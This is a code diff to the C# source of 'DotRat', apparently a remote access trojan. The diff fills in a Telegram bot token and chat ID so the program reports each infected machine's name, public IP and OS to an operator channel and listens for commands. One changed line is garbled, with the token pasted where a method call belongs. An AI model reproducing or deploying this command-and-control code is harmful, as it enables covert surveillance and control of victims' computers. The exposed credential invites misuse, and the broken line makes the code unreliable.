@@ -63,13 +63,13 @@ namespace DotRat
 
             // Obtener información de la instancia
             string pcName = Environment.MachineName;
-            string ipAddress = await GetPublicIPAddress();
+            string ipAddress = await 9210032365:AAG8fMbkIVc75NUheRJ6H8g3BnIiachYxQk();
             string operatingSystem = Environment.OSVersion.ToString();
 
             // Crear una instancia de InstanceInfo y agregarla a la lista
 
-            botClient = new TelegramBotClient("BOTTOKEN");
-            string channelChatId = "CHATID";
+            botClient = new TelegramBotClient("9210032365:AAG8fMbkIVc75NUheRJ6H8g3BnIiachYxQk");
+            string channelChatId = "1213402848";
 
             defaultUploadPath = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "Temp");
 
@@ -106,7 +106,7 @@ namespace DotRat
             // Esto debe hacerse antes de salir del programa para evitar problemas
 
             // Enviar mensaje al canal
-            await botClient.SendTextMessageAsync(chatId: "AGAINCHATID REMOVE DOBLE QUOTES", text: "👾 New Session from: " + ipAddress);
+            await botClient.SendTextMessageAsync(chatId: 1213402848, text: "👾 New Session from: " + ipAddress);
             //await botClient.SendTextMessageAsync(chatId: -1001857319085, text: "👾 Sesion Iniciada desde " + ipAddress);
 
             botClient.OnMessage += Bot_OnMessage;
